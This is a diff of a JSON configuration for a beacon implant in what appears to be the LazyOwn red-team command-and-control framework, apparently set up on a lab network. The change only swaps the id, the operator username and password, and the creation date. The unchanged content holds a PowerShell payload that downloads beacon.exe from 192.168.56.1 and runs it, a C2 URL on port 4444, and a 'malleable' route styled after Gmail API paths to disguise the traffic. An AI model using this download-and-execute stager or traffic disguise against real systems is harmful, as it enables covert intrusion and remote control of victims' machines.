@@ -1,5 +1,5 @@
 {
-    "id": "cuCs0Pid9GPL",
+    "id": "xcPTltjeS8K9",
     "name": "lazyown_auto",
     "runtime_client_id": true,
     "binary": "/home/grisun0/LazyOwn/external/.exploit/beacon/beacon.exe",
@@ -12,9 +12,9 @@
     "maleable_route": "/gmail/v1/users/",
     "url": "https://192.168.56.1:4444",
     "sleep": "6",
-    "username": "operator_19m3037k",
-    "password": "v^c)GHzh)U$brm5NlUR&",
+    "username": "operator_jt4x06c4",
+    "password": "!q^loynNedDb)+_E2DyT",
     "working_path": "/home/grisun0/LazyOwn/external/.exploit/beacon",
     "payload": "powershell -c 'Invoke-WebRequest 'http://192.168.56.1/beacon.exe' -OutFile 'beacon.exe'; Start-Process 'beacon.exe''",
-    "created": "2026-12-18 00:11:06"
+    "created": "2026-12-21 10:22:00"
 }
